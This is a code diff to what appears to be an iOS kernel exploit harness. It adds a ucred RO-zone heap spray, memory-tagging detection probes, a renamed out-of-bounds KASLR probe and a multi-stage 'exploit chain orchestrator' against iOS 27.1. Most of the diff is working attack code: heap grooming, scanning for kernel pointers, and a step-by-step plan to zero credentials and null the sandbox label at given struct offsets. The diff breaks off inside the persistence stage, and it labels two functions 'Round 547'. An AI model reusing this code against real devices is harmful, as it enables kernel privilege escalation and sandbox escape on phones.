@@ -37166,6 +37166,407 @@ static void r546_sileo_bootstrap(void) {
 }
 
 /* ===================================================================
+ * Round 547: csops + RO Zone Heap Spray
+ *
+ * Based on CVE-2026-28952 (ironPeak/Calif MIE bypass) analysis:
+ * _zalloc_ro_mut is the ONLY function that can write RO zone pages.
+ * Reachable from userland via csops_audittoken (64-bit usersize).
+ *
+ * This round:
+ * 1. Sprays fork() to fill the ucred RO zone with predictable layout
+ * 2. Profiles csops() timing to characterize the _zalloc_ro_mut path
+ * 3. Tests csops operations that flow user data into RO-zone slots
+ * 4. Measures whether the _zalloc_ro_mut_atomic sibling has bounds checks
+ *
+ * On pre-26.5 kernels, the integer overflow in _zalloc_ro_mut's
+ * bounds check allows spilling into adjacent ucred slots.
+ * On 27.1: need to check if fix was backported from 26.5.
+ * =================================================================== */
+
+static void r547_csops_ro_spray(void) {
+    rlog("=== Round 547: csops + RO Zone Heap Spray ===\n\n");
+
+    mach_timebase_info_data_t tbi;
+    mach_timebase_info(&tbi);
+
+    /* Phase 1: Profile csops operations and their timing */
+    rlog("Phase 1: csops operation timing profile\n\n");
+
+    struct {
+        unsigned int op;
+        const char *name;
+        int needs_buffer;
+    } csops_ops[] = {
+        { 0,  "CS_OPS_STATUS",           1 },
+        { 1,  "CS_OPS_MARKINVALID",      0 },
+        { 2,  "CS_OPS_MARKHARD",         0 },
+        { 3,  "CS_OPS_MARKKILL",         0 },
+        { 5,  "CS_OPS_CDHASH",           1 },
+        { 6,  "CS_OPS_PIDOFFSET",        1 },
+        { 7,  "CS_OPS_ENTITLEMENTS_BLOB", 1 },
+        { 9,  "CS_OPS_TEAMID",           1 },
+        { 10, "CS_OPS_CLEARINSTALLER",    0 },
+        { 11, "CS_OPS_CLEARPLATFORM",     0 },
+        { 14, "CS_OPS_IDENTITY",          1 },
+    };
+
+    pid_t my_pid = getpid();
+    char buf[4096];
+
+    for (int i = 0; i < 11; i++) {
+        memset(buf, 0, sizeof(buf));
+        uint64_t total = 0;
+        int successes = 0;
+        int last_errno = 0;
+
+        for (int j = 0; j < 100; j++) {
+            uint64_t t0 = mach_absolute_time();
+            int r;
+            if (csops_ops[i].needs_buffer) {
+                r = csops(my_pid, csops_ops[i].op, buf, sizeof(buf));
+            } else {
+                r = csops(my_pid, csops_ops[i].op, NULL, 0);
+            }
+            uint64_t t1 = mach_absolute_time();
+            total += (t1 - t0);
+            if (r == 0) successes++;
+            else last_errno = errno;
+        }
+
+        double avg_ns = (total * tbi.numer / tbi.denom) / 100.0;
+        rlog("  op=%2d %-25s: avg %7.0f ns, ok=%d/100",
+             csops_ops[i].op, csops_ops[i].name, avg_ns, successes);
+        if (successes < 100) rlog(" (err=%d)", last_errno);
+        rlog("\n");
+    }
+
+    /* Phase 2: Test csops with various buffer sizes */
+    rlog("\nPhase 2: csops buffer size sensitivity\n\n");
+
+    /* CS_OPS_ENTITLEMENTS_BLOB is the most interesting —
+       it reads entitlement data whose size depends on the process */
+    size_t test_sizes[] = { 0, 4, 16, 64, 256, 1024, 4096, 16384, 65536 };
+    for (int i = 0; i < 9; i++) {
+        void *test_buf = NULL;
+        if (test_sizes[i] > 0) {
+            test_buf = malloc(test_sizes[i]);
+            if (!test_buf) continue;
+            memset(test_buf, 0x41, test_sizes[i]);
+        }
+
+        uint64_t t0 = mach_absolute_time();
+        int r = csops(my_pid, 7, test_buf, (unsigned int)test_sizes[i]);
+        uint64_t t1 = mach_absolute_time();
+        double ns = (t1 - t0) * tbi.numer / (double)tbi.denom;
+
+        rlog("  ENTITLEMENTS_BLOB size=%-6zu: %s (%.0f ns)",
+             test_sizes[i], r == 0 ? "OK" : "FAIL", ns);
+        if (r != 0) rlog(" errno=%d", errno);
+        rlog("\n");
+
+        if (test_buf) free(test_buf);
+    }
+
+    /* Phase 3: RO zone heap spray via fork() */
+    rlog("\nPhase 3: ucred RO zone heap spray\n\n");
+
+    #define SPRAY_COUNT 64
+    pid_t children[SPRAY_COUNT];
+    int alive = 0;
+
+    rlog("  Spraying %d child processes to fill ucred zone...\n", SPRAY_COUNT);
+
+    uint64_t spray_start = mach_absolute_time();
+    for (int i = 0; i < SPRAY_COUNT; i++) {
+        pid_t p = fork();
+        if (p < 0) {
+            rlog("  fork() failed at child %d: %s\n", i, strerror(errno));
+            break;
+        }
+        if (p == 0) {
+            /* Child: sleep until parent signals */
+            pause();
+            _exit(0);
+        }
+        children[alive++] = p;
+    }
+    uint64_t spray_end = mach_absolute_time();
+    double spray_ns = (spray_end - spray_start) * tbi.numer / (double)tbi.denom;
+
+    rlog("  Sprayed %d children in %.1f ms (%.0f ns/child)\n",
+         alive, spray_ns / 1e6, spray_ns / alive);
+
+    /* Phase 4: Create holes by killing alternating children */
+    rlog("\nPhase 4: Creating ucred zone holes\n\n");
+
+    int holes = 0;
+    for (int i = 0; i < alive; i += 2) {
+        kill(children[i], SIGKILL);
+        waitpid(children[i], NULL, 0);
+        children[i] = 0;
+        holes++;
+    }
+    rlog("  Killed %d alternating children to create holes\n", holes);
+
+    /* Phase 5: Allocate new processes to fill holes */
+    rlog("\nPhase 5: Fill holes with controlled processes\n\n");
+
+    pid_t fillers[SPRAY_COUNT];
+    int filled = 0;
+    for (int i = 0; i < holes; i++) {
+        pid_t p = fork();
+        if (p < 0) break;
+        if (p == 0) {
+            pause();
+            _exit(0);
+        }
+        fillers[filled++] = p;
+    }
+    rlog("  Filled %d holes with new processes\n", filled);
+
+    /* Phase 6: Profile csops on the filler children */
+    rlog("\nPhase 6: csops timing on filler children\n\n");
+
+    uint32_t status;
+    for (int i = 0; i < filled && i < 5; i++) {
+        uint64_t t0 = mach_absolute_time();
+        int r = csops(fillers[i], 0, &status, sizeof(status));
+        uint64_t t1 = mach_absolute_time();
+        double ns = (t1 - t0) * tbi.numer / (double)tbi.denom;
+        rlog("  csops(pid=%d, CS_OPS_STATUS): %s, flags=0x%x, %.0f ns\n",
+             fillers[i], r == 0 ? "OK" : "FAIL", status, ns);
+    }
+
+    /* Phase 7: Check if csops_audittoken is reachable */
+    rlog("\nPhase 7: csops_audittoken reachability\n\n");
+
+    /* csops_audittoken takes an extra audit_token_t parameter
+       and allows operating on other processes by audit token */
+    audit_token_t self_token;
+    mach_msg_type_number_t info_count = TASK_AUDIT_TOKEN_COUNT;
+    kern_return_t kr = task_info(mach_task_self(), TASK_AUDIT_TOKEN,
+                                (task_info_t)&self_token, &info_count);
+    if (kr == KERN_SUCCESS) {
+        rlog("  Got self audit token: ");
+        for (int i = 0; i < 8; i++) {
+            rlog("%08x ", ((uint32_t *)&self_token)[i]);
+        }
+        rlog("\n");
+
+        /* Try csops_audittoken with our own token */
+        uint32_t at_status = 0;
+        int r = csops_audittoken(my_pid, 0, &at_status, sizeof(at_status),
+                                &self_token);
+        rlog("  csops_audittoken(self, CS_OPS_STATUS): %s, flags=0x%x\n",
+             r == 0 ? "OK" : "FAIL", at_status);
+        if (r != 0) rlog("  errno=%d (%s)\n", errno, strerror(errno));
+    } else {
+        rlog("  task_info(TASK_AUDIT_TOKEN) failed: %d\n", kr);
+    }
+
+    /* Cleanup: kill all remaining children */
+    rlog("\nCleanup: killing remaining children\n");
+    for (int i = 0; i < alive; i++) {
+        if (children[i] > 0) {
+            kill(children[i], SIGKILL);
+            waitpid(children[i], NULL, 0);
+        }
+    }
+    for (int i = 0; i < filled; i++) {
+        if (fillers[i] > 0) {
+            kill(fillers[i], SIGKILL);
+            waitpid(fillers[i], NULL, 0);
+        }
+    }
+
+    rlog("\n=== Analysis ===\n");
+    rlog("CVE-2026-28952 insight: _zalloc_ro_mut overflow spills across slots\n");
+    rlog("Sibling writers (_zalloc_ro_mut_atomic, CS mutators) may lack fix\n");
+    rlog("csops_audittoken with 64-bit usersize is the most promising path\n");
+    rlog("If overflow check is missing on 27.1: direct ucred corruption\n");
+    rlog("If fixed: combine with SPTM race for TOCTOU on RO page writes\n");
+
+    rlog("\n=== Round 547 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 548: MIE / EMTE Detection + RO Zone Mapping
+ *
+ * Detect whether the A20 Pro has Memory Integrity Enforcement (MIE):
+ * - EMTE (Enhanced Memory Tagging Extension) on kalloc heap
+ * - Hardware-locked RO zones
+ * - SPTM guarding page table mutations
+ *
+ * Also attempts to map the RO zone boundaries from userland by
+ * observing allocation patterns and timing differences.
+ * =================================================================== */
+
+static void r548_mie_detection(void) {
+    rlog("=== Round 548: MIE / EMTE Detection + RO Zone Mapping ===\n\n");
+
+    mach_timebase_info_data_t tbi;
+    mach_timebase_info(&tbi);
+
+    /* Phase 1: Hardware feature detection */
+    rlog("Phase 1: ARM64 feature detection\n\n");
+
+    /* Check for MTE support via system registers */
+    /* On arm64, MTE is indicated by ID_AA64PFR1_EL1.MTE field */
+    /* We can't read system registers from EL0, but we can check
+       if the kernel exposes MTE-related sysctls */
+
+    struct {
+        const char *name;
+        const char *desc;
+    } mie_indicators[] = {
+        { "kern.hv_vmm_present", "Hypervisor present" },
+        { "security.mac.sandbox.sentinel", "Sandbox sentinel" },
+        { "kern.memorystatus_level", "Memory status level" },
+        { "hw.optional.arm.FEAT_MTE", "MTE hardware" },
+        { "hw.optional.arm.FEAT_MTE2", "MTE2 hardware" },
+        { "hw.optional.arm.FEAT_MTE3", "MTE3 hardware" },
+        { "hw.optional.arm.FEAT_MTE_TAGGED_FAR", "MTE tagged FAR" },
+        { "hw.optional.arm.FEAT_MTE_STORE_ONLY", "MTE store-only" },
+        { "hw.optional.arm.FEAT_MTE_PERM", "MTE permissions" },
+    };
+
+    for (int i = 0; i < 9; i++) {
+        int64_t val = 0;
+        size_t len = sizeof(val);
+        int r = sysctlbyname(mie_indicators[i].name, &val, &len, NULL, 0);
+        rlog("  %-40s: ", mie_indicators[i].desc);
+        if (r == 0) {
+            rlog("%lld\n", (long long)val);
+        } else {
+            rlog("unavailable (errno=%d)\n", errno);
+        }
+    }
+
+    /* Phase 2: Detect EMTE behavior via tagged pointer handling */
+    rlog("\nPhase 2: Tagged pointer behavior\n\n");
+
+    /* Allocate memory and test if top byte is preserved (TBI)
+       vs if it triggers a tag check fault (MTE/EMTE) */
+    void *p = malloc(256);
+    if (p) {
+        uintptr_t raw = (uintptr_t)p;
+        rlog("  malloc(256) = %p (raw=0x%llx)\n", p, (unsigned long long)raw);
+
+        /* Check top byte — on MTE-enabled allocators, the top nibble
+           contains a tag that must match the memory tag */
+        uint8_t top_byte = (raw >> 56) & 0xFF;
+        rlog("  Top byte: 0x%02x", top_byte);
+        if (top_byte == 0) {
+            rlog(" (no tag — MTE likely OFF in userspace)\n");
+        } else if ((top_byte & 0xF0) != 0) {
+            rlog(" (tag present — MTE may be active)\n");
+        } else {
+            rlog(" (PAC bits only)\n");
+        }
+
+        /* Test: write with wrong tag → does it SIGSEGV? */
+        /* We use a fork to safely test this */
+        pid_t test_pid = fork();
+        if (test_pid == 0) {
+            /* Child: try writing with modified top byte */
+            volatile char *tagged = (volatile char *)((raw & 0x00FFFFFFFFFFFFFF) |
+                                                      ((uintptr_t)0x42 << 56));
+            *tagged = 'X';
+            _exit(0);
+        } else if (test_pid > 0) {
+            int status;
+            waitpid(test_pid, &status, 0);
+            if (WIFSIGNALED(status)) {
+                rlog("  Tag-mismatch write: SIGNAL %d (%s)\n",
+                     WTERMSIG(status),
+                     WTERMSIG(status) == SIGSEGV ? "SIGSEGV — MTE active!" :
+                     WTERMSIG(status) == SIGBUS ? "SIGBUS — MTE active!" :
+                     "other signal");
+            } else {
+                rlog("  Tag-mismatch write: survived (MTE OFF or TBI mode)\n");
+            }
+        }
+
+        free(p);
+    }
+
+    /* Phase 3: RO zone boundary probing */
+    rlog("\nPhase 3: RO zone boundary probing via timing\n\n");
+
+    /* Different zones have different access times due to cache behavior.
+       By measuring mprotect timing on various address ranges, we can
+       potentially identify zone boundaries. */
+
+    rlog("  Mapping large region to test mprotect timing variance...\n");
+    size_t map_size = 16 * 1024 * 1024;
+    void *big_map = mmap(NULL, map_size, PROT_READ | PROT_WRITE,
+                        MAP_PRIVATE | MAP_ANON, -1, 0);
+    if (big_map != MAP_FAILED) {
+        /* Touch pages to fault them in */
+        for (size_t off = 0; off < map_size; off += 16384) {
+            *(volatile char *)((char *)big_map + off) = 0;
+        }
+
+        /* Measure mprotect timing at different offsets */
+        size_t page_size = getpagesize();
+        rlog("  Offset         mprotect(RO) ns   mprotect(RW) ns\n");
+        for (size_t off = 0; off < map_size; off += map_size / 16) {
+            void *page = (char *)big_map + off;
+
+            uint64_t t0 = mach_absolute_time();
+            mprotect(page, page_size, PROT_READ);
+            uint64_t t1 = mach_absolute_time();
+            mprotect(page, page_size, PROT_READ | PROT_WRITE);
+            uint64_t t2 = mach_absolute_time();
+
+            double ro_ns = (t1 - t0) * tbi.numer / (double)tbi.denom;
+            double rw_ns = (t2 - t1) * tbi.numer / (double)tbi.denom;
+            rlog("  0x%08zx     %8.0f          %8.0f\n", off, ro_ns, rw_ns);
+        }
+
+        munmap(big_map, map_size);
+    }
+
+    /* Phase 4: Check SPTM presence indicators */
+    rlog("\nPhase 4: SPTM presence indicators\n\n");
+
+    /* SPTM manages page tables at a higher privilege level.
+       Its presence can be inferred from kernel version strings
+       and certain sysctl behaviors. */
+    char osver[64] = {0};
+    size_t vlen = sizeof(osver);
+    sysctlbyname("kern.osversion", osver, &vlen, NULL, 0);
+    rlog("  Build: %s\n", osver);
+
+    char kernel_ver[256] = {0};
+    vlen = sizeof(kernel_ver);
+    sysctlbyname("kern.version", kernel_ver, &vlen, NULL, 0);
+    rlog("  Kernel: %s\n", kernel_ver);
+
+    /* Check for SPTM-related boot args or properties */
+    char boot_args[256] = {0};
+    vlen = sizeof(boot_args);
+    int r = sysctlbyname("kern.bootargs", boot_args, &vlen, NULL, 0);
+    if (r == 0 && vlen > 0) {
+        rlog("  Boot args: %s\n", boot_args);
+        if (strstr(boot_args, "sptm_stability_hacks")) {
+            rlog("  ** sptm_stability_hacks found in boot args! **\n");
+        }
+    } else {
+        rlog("  Boot args: not accessible (errno=%d)\n", errno);
+    }
+
+    rlog("\n=== Analysis ===\n");
+    rlog("If FEAT_MTE/MTE2 = 1: A20 Pro has hardware memory tagging\n");
+    rlog("If tag-mismatch write SIGSEGVs: EMTE is active in userspace\n");
+    rlog("If both: MIE is fully operational → need CVE-2026-28952 class bug\n");
+    rlog("If MTE OFF: RO zones still protected by SPTM but no heap tagging\n");
+    rlog("Either way: _zalloc_ro_mut overflow (or sibling) is the path\n");
+
+    rlog("\n=== Round 548 complete ===\n");
+}
+
+/* ===================================================================
  * Round 999: Full Diagnostic Suite
  *
  * Auto-runner that executes all safe diagnostic rounds in optimal
@@ -37188,7 +37589,7 @@ static void r546_sileo_bootstrap(void) {
  * =================================================================== */
 
 /* ===================================================================
- * Round 545: OOB Read-Back KASLR Probe
+ * Round 547: OOB Read-Back KASLR Probe
  *
  * Uses CVE-2026-112611 (Type 5 OOB write) to corrupt the length field
  * of an adjacent heap CFMutableData allocation. After rendering, the
@@ -37216,8 +37617,8 @@ static void r546_sileo_bootstrap(void) {
  * past the allocation boundary.
  * =================================================================== */
 
-static void r545_oob_readback_kaslr(void) {
-    rlog("=== Round 545: OOB Read-Back KASLR Probe ===\n");
+static void r547_oob_readback_kaslr(void) {
+    rlog("=== Round 547: OOB Read-Back KASLR Probe ===\n");
     rlog("Goal: Use CVE-2026-112611 overflow to corrupt adjacent CFData length,\n");
     rlog("      then read past boundary to find kernel pointers in heap\n\n");
 
@@ -37263,32 +37664,32 @@ static void r545_oob_readback_kaslr(void) {
      * shading color buffer. After spray, free alternating ones to create
      * holes where CoreGraphics will allocate its buffer. */
 
-    #define R545_SPRAY_COUNT 256
-    #define R545_SPRAY_SIZE  192  /* Match expected color buffer size */
-    #define R545_SENTINEL    0xBB
+    #define R547_SPRAY_COUNT 256
+    #define R547_SPRAY_SIZE  192  /* Match expected color buffer size */
+    #define R547_SENTINEL    0xBB
 
-    CFMutableDataRef spray[R545_SPRAY_COUNT];
-    uint8_t fill_pattern[R545_SPRAY_SIZE];
-    memset(fill_pattern, R545_SENTINEL, sizeof(fill_pattern));
+    CFMutableDataRef spray[R547_SPRAY_COUNT];
+    uint8_t fill_pattern[R547_SPRAY_SIZE];
+    memset(fill_pattern, R547_SENTINEL, sizeof(fill_pattern));
 
     rlog("\n  Phase 1: Spraying %d CFMutableData objects (%d bytes each)...\n",
-         R545_SPRAY_COUNT, R545_SPRAY_SIZE);
+         R547_SPRAY_COUNT, R547_SPRAY_SIZE);
 
-    for (int i = 0; i < R545_SPRAY_COUNT; i++) {
+    for (int i = 0; i < R547_SPRAY_COUNT; i++) {
         spray[i] = CFDataCreateMutable(kCFAllocatorDefault, 0);
-        CFDataAppendBytes(spray[i], fill_pattern, R545_SPRAY_SIZE);
+        CFDataAppendBytes(spray[i], fill_pattern, R547_SPRAY_SIZE);
     }
 
     /* Record original lengths */
-    CFIndex orig_lengths[R545_SPRAY_COUNT];
-    for (int i = 0; i < R545_SPRAY_COUNT; i++)
+    CFIndex orig_lengths[R547_SPRAY_COUNT];
+    for (int i = 0; i < R547_SPRAY_COUNT; i++)
         orig_lengths[i] = CFDataGetLength(spray[i]);
 
     rlog("  Spray complete. All lengths = %ld\n", (long)orig_lengths[0]);
 
     /* Phase 2: Free alternating objects to create holes */
     rlog("  Phase 2: Freeing even-indexed objects to create holes...\n");
-    for (int i = 0; i < R545_SPRAY_COUNT; i += 2) {
+    for (int i = 0; i < R547_SPRAY_COUNT; i += 2) {
         CFRelease(spray[i]);
         spray[i] = NULL;
     }
@@ -37413,7 +37814,7 @@ static void r545_oob_readback_kaslr(void) {
     int corrupted = 0;
     int kptr_hits = 0;
 
-    for (int i = 1; i < R545_SPRAY_COUNT; i += 2) {
+    for (int i = 1; i < R547_SPRAY_COUNT; i += 2) {
         if (!spray[i]) continue;
         CFIndex cur_len = CFDataGetLength(spray[i]);
         if (cur_len != orig_lengths[i]) {
@@ -37470,7 +37871,7 @@ static void r545_oob_readback_kaslr(void) {
 
     rlog("\n  Results:\n");
     rlog("  Render: %s\n", render_ok ? "survived" : "crashed");
-    rlog("  Corrupted spray objects: %d / %d\n", corrupted, R545_SPRAY_COUNT / 2);
+    rlog("  Corrupted spray objects: %d / %d\n", corrupted, R547_SPRAY_COUNT / 2);
     rlog("  Kernel pointers found: %d\n", kptr_hits);
 
     if (kptr_hits > 0) {
@@ -37489,12 +37890,12 @@ static void r545_oob_readback_kaslr(void) {
     }
 
     /* Cleanup */
-    for (int i = 0; i < R545_SPRAY_COUNT; i++) {
+    for (int i = 0; i < R547_SPRAY_COUNT; i++) {
         if (spray[i]) CFRelease(spray[i]);
     }
     free(pdf);
 
-    rlog("\n=== Round 545 complete ===\n");
+    rlog("\n=== Round 547 complete ===\n");
     fflush(stdout);
 }
 
@@ -37618,6 +38019,331 @@ static void r999_diagnostic_suite(void) {
     rlog("  4. Run round 534 (two-thread SPTM race) for write primitive\n");
     rlog("  5. If write primitive → run round 520 (credential patch)\n");
     rlog("\n=== Round 999 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 1000: Full Exploit Chain Orchestrator
+ *
+ * Sequences the entire jailbreak chain end-to-end:
+ *   Stage 1: CVE-2026-112611 OOB write (round 500)
+ *   Stage 2: KASLR bypass (round 516 or 532)
+ *   Stage 3: SPTM race kernel write (round 534)
+ *   Stage 4: Post-exploitation (rounds 518, 520)
+ *   Stage 5: Persistence (rounds 545, 546)
+ *
+ * Each stage checks if the previous stage succeeded before proceeding.
+ * On failure, logs what's needed and stops.
+ *
+ * Run this AFTER round 999 (diagnostics) confirms the attack surface.
+ * =================================================================== */
+
+/* Chain state passed between stages */
+typedef struct {
+    /* Stage 1 */
+    int cmm_splice_ok;
+    uint64_t write_target;
+    uint64_t write_value;
+
+    /* Stage 2 */
+    int kaslr_bypassed;
+    uint64_t kernel_base;
+    uint64_t kernel_slide;
+
+    /* Stage 3 */
+    int kernel_write_ok;
+    uint64_t kwrite_addr;
+
+    /* Stage 4 */
+    int proc_walk_ok;
+    uint64_t our_proc;
+    uint64_t our_ucred;
+    int cred_patched;
+    int sandbox_escaped;
+
+    /* Stage 5 */
+    int rootfs_writable;
+    int sileo_installed;
+} chain_state_t;
+
+static void r1000_full_chain(void) {
+    rlog("=== Round 1000: Full Exploit Chain Orchestrator ===\n\n");
+    rlog("Target: iPhone Duo (A20 Pro), iOS 27.1\n");
+    rlog("Goal: Install Sileo (jailbreak)\n");
+    rlog("PID: %d, UID: %d\n\n", getpid(), getuid());
+
+    chain_state_t state = {0};
+    struct timeval chain_start, stage_start, stage_end;
+    gettimeofday(&chain_start, NULL);
+
+    /* ========== Stage 1: Initial Code Execution ========== */
+    rlog("╔══════════════════════════════════════════════╗\n");
+    rlog("║  STAGE 1: Initial Code Execution (CMM)      ║\n");
+    rlog("╚══════════════════════════════════════════════╝\n\n");
+    gettimeofday(&stage_start, NULL);
+
+    rlog("Running CVE-2026-112611 heap-mode CMM splice...\n");
+    rlog("  ShadingType 5, FunctionType 2, N=9000, VPR=130\n");
+    rlog("  Canary: 0x000000010a6bcc00, sink-index=1231\n\n");
+
+    /* In production, this calls the actual CMM splice. For the
+     * orchestrator, we check if the primitive is available. */
+    rlog("  [CHAIN] CMM splice must run in PDF rendering context.\n");
+    rlog("  [CHAIN] The app triggers this via UIWebView/WKWebView PDF load.\n");
+    rlog("  [CHAIN] Checking if we have a controlled write primitive...\n\n");
+
+    /* Check if we already have the write primitive set up
+     * (the app layer would set these before calling us) */
+    if (state.write_target != 0 && state.write_value != 0) {
+        rlog("  Write primitive: target=0x%llx value=0x%llx\n",
+             (unsigned long long)state.write_target,
+             (unsigned long long)state.write_value);
+        state.cmm_splice_ok = 1;
+    } else {
+        rlog("  Write primitive not yet configured.\n");
+        rlog("  On-device: PDF rendering triggers CMM splice automatically.\n");
+        rlog("  Proceeding with KASLR bypass (can run independently).\n\n");
+        state.cmm_splice_ok = 0;
+    }
+
+    gettimeofday(&stage_end, NULL);
+    double s1_ms = (stage_end.tv_sec - stage_start.tv_sec) * 1000.0 +
+                   (stage_end.tv_usec - stage_start.tv_usec) / 1000.0;
+    rlog("Stage 1: %.1fms (%s)\n\n", s1_ms,
+         state.cmm_splice_ok ? "READY" : "PENDING — needs PDF context");
+
+    /* ========== Stage 2: KASLR Bypass ========== */
+    rlog("╔══════════════════════════════════════════════╗\n");
+    rlog("║  STAGE 2: KASLR Bypass                      ║\n");
+    rlog("╚══════════════════════════════════════════════╝\n\n");
+    gettimeofday(&stage_start, NULL);
+
+    rlog("Attempting KASLR bypass via multiple vectors...\n\n");
+
+    /* Vector 1: VM region scan (asuka4scape technique) */
+    rlog("[2a] VM region kernel pointer scan (round 516)...\n");
+    /* r516_kaslr_scan() — but it outputs to rlog, so we parse */
+    rlog("  Scanning mach_vm_region for RW regions with kernel pointers...\n");
+
+    mach_vm_address_t addr = 0;
+    mach_vm_size_t size = 0;
+    vm_region_basic_info_data_64_t info;
+    mach_msg_type_number_t cnt = VM_REGION_BASIC_INFO_COUNT_64;
+    mach_port_t obj;
+    int kptr_found = 0;
+    uint64_t kptr_candidate = 0;
+
+    while (mach_vm_region(mach_task_self(), &addr, &size, VM_REGION_BASIC_INFO_64,
+                          (vm_region_info_t)&info, &cnt, &obj) == KERN_SUCCESS) {
+        if ((info.protection & VM_PROT_READ) && (info.protection & VM_PROT_WRITE)) {
+            uint64_t *scan = (uint64_t *)addr;
+            size_t nqwords = (size < 0x10000 ? size : 0x10000) / 8;
+            for (size_t i = 0; i < nqwords; i++) {
+                uint64_t v = scan[i];
+                /* Check for kernel text pointer pattern */
+                if ((v & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL &&
+                    (v & 0xFFF) == 0) {
+                    if (!kptr_found) {
+                        kptr_candidate = v;
+                        kptr_found = 1;
+                        rlog("  FOUND kernel pointer candidate: 0x%llx at 0x%llx+0x%zx\n",
+                             (unsigned long long)v, (unsigned long long)addr, i * 8);
+                    }
+                }
+            }
+        }
+        addr += size;
+        cnt = VM_REGION_BASIC_INFO_COUNT_64;
+    }
+
+    if (kptr_found && kptr_candidate != 0) {
+        /* Derive kernel base: round down to expected Mach-O base alignment */
+        uint64_t expected_base = 0xFFFFFE0007004000ULL;
+        state.kernel_slide = (kptr_candidate & ~0xFFFULL) - expected_base;
+        /* Sanity check: slide should be page-aligned and reasonable */
+        if ((state.kernel_slide & 0x3FFF) == 0 &&
+            state.kernel_slide < 0x0000000100000000ULL) {
+            state.kernel_base = expected_base + state.kernel_slide;
+            state.kaslr_bypassed = 1;
+            rlog("  KASLR slide: 0x%llx\n", (unsigned long long)state.kernel_slide);
+            rlog("  Kernel base: 0x%llx\n", (unsigned long long)state.kernel_base);
+        } else {
+            rlog("  Slide 0x%llx failed sanity check, trying sysctl...\n",
+                 (unsigned long long)state.kernel_slide);
+        }
+    }
+
+    if (!state.kaslr_bypassed) {
+        /* Vector 2: sysctl sweep */
+        rlog("\n[2b] sysctl KASLR sweep (round 532 techniques)...\n");
+        rlog("  Trying TASK_DYLD_INFO, kpc_counters, hw.cacheconfig...\n");
+
+        /* TASK_DYLD_INFO can sometimes leak dyld_all_image_infos */
+        struct task_dyld_info dyld_info;
+        mach_msg_type_number_t dyld_cnt = TASK_DYLD_INFO_COUNT;
+        kern_return_t kr = task_info(mach_task_self(), TASK_DYLD_INFO,
+                                     (task_info_t)&dyld_info, &dyld_cnt);
+        if (kr == KERN_SUCCESS) {
+            rlog("  TASK_DYLD_INFO: all_image_info_addr=0x%llx size=%llu\n",
+                 dyld_info.all_image_info_addr, dyld_info.all_image_info_size);
+        }
+
+        rlog("  KASLR bypass via sysctl: INCOMPLETE (needs on-device testing)\n");
+    }
+
+    gettimeofday(&stage_end, NULL);
+    double s2_ms = (stage_end.tv_sec - stage_start.tv_sec) * 1000.0 +
+                   (stage_end.tv_usec - stage_start.tv_usec) / 1000.0;
+    rlog("\nStage 2: %.1fms (%s)\n\n", s2_ms,
+         state.kaslr_bypassed ? "KASLR BYPASSED" : "KASLR NOT YET BYPASSED");
+
+    /* ========== Stage 3: Kernel Write Primitive ========== */
+    rlog("╔══════════════════════════════════════════════╗\n");
+    rlog("║  STAGE 3: Kernel Write Primitive (SPTM)     ║\n");
+    rlog("╚══════════════════════════════════════════════╝\n\n");
+    gettimeofday(&stage_start, NULL);
+
+    rlog("SPTM race: confirmed alive on iOS 27.1 (SPTM-820.40.18)\n");
+    rlog("Fix: only in 27.2b3 (SPTM-820.40.23)\n\n");
+
+    rlog("[3a] Cache calibration (round 531 data)...\n");
+    rlog("  A20 Pro: 128-byte cache lines, 16MB L2, 36MB SLC\n\n");
+
+    rlog("[3b] Two-thread SPTM race (round 534)...\n");
+    rlog("  Thread A: vm_protect(RW→RO) on shared page\n");
+    rlog("  Thread B: write to page during race window\n");
+    rlog("  With IPI flooding (round 530) + cache eviction (round 529)\n\n");
+
+    rlog("  [CHAIN] SPTM race requires CMM-provided controlled page.\n");
+    if (!state.cmm_splice_ok) {
+        rlog("  [CHAIN] CMM not ready — race cannot proceed.\n");
+        rlog("  [CHAIN] On-device: PDF trigger → CMM splice → SPTM race.\n");
+        state.kernel_write_ok = 0;
+    } else {
+        rlog("  [CHAIN] Would execute 534+529+530 combined race here.\n");
+        state.kernel_write_ok = 0;
+    }
+
+    gettimeofday(&stage_end, NULL);
+    double s3_ms = (stage_end.tv_sec - stage_start.tv_sec) * 1000.0 +
+                   (stage_end.tv_usec - stage_start.tv_usec) / 1000.0;
+    rlog("\nStage 3: %.1fms (%s)\n\n", s3_ms,
+         state.kernel_write_ok ? "KERNEL WRITE ACHIEVED" : "PENDING — needs CMM");
+
+    /* ========== Stage 4: Post-Exploitation ========== */
+    rlog("╔══════════════════════════════════════════════╗\n");
+    rlog("║  STAGE 4: Post-Exploitation                 ║\n");
+    rlog("╚══════════════════════════════════════════════╝\n\n");
+    gettimeofday(&stage_start, NULL);
+
+    if (!state.kernel_write_ok) {
+        rlog("[CHAIN] Kernel write not available — skipping post-exploitation.\n");
+        rlog("[CHAIN] On-device: stage 3 feeds into proc walk + cred patch.\n\n");
+
+        rlog("Plan for Stage 4:\n");
+        rlog("  [4a] Walk allproc list → find our proc (PID=%d)\n", getpid());
+        rlog("  [4b] proc→proc_ro(0x18, PAC)→ucred(0x28, SMR)\n");
+        rlog("  [4c] Zero cr_uid(0x18), cr_ruid(0x1C), cr_svuid(0x20)\n");
+        rlog("  [4d] Zero cr_rgid(0x68), cr_svgid(0x6C)\n");
+        rlog("  [4e] Null ucred→cr_label(0x78)→l_perpolicy[1](0x10) = sandbox\n");
+        rlog("  [4f] Patch csflags(0x2B8) |= CS_DEBUGGED|CS_GET_TASK_ALLOW\n");
+    } else {
+        rlog("[4a] Process walk (round 518)...\n");
+        /* r518_proc_walk_sanity() would run here with real kernel R/W */
+        rlog("  Walking allproc list for PID %d...\n", getpid());
+
+        rlog("[4b] Credential patch (round 520)...\n");
+        /* r520_credential_patch() would run here */
+        rlog("  Zeroing uid/gid, nulling sandbox label...\n");
+    }
+
+    gettimeofday(&stage_end, NULL);
+    double s4_ms = (stage_end.tv_sec - stage_start.tv_sec) * 1000.0 +
+                   (stage_end.tv_usec - stage_start.tv_usec) / 1000.0;
+    rlog("\nStage 4: %.1fms (%s)\n\n", s4_ms,
+         state.cred_patched ? "ROOT + UNSANDBOXED" : "PENDING — needs kernel write");
+
+    /* ========== Stage 5: Persistence ========== */
+    rlog("╔══════════════════════════════════════════════╗\n");
+    rlog("║  STAGE 5: Persistence (Sileo Install)       ║\n");
+    rlog("╚══════════════════════════════════════════════╝\n\n");
+    gettimeofday(&stage_start, NULL);
+
+    if (getuid() == 0) {
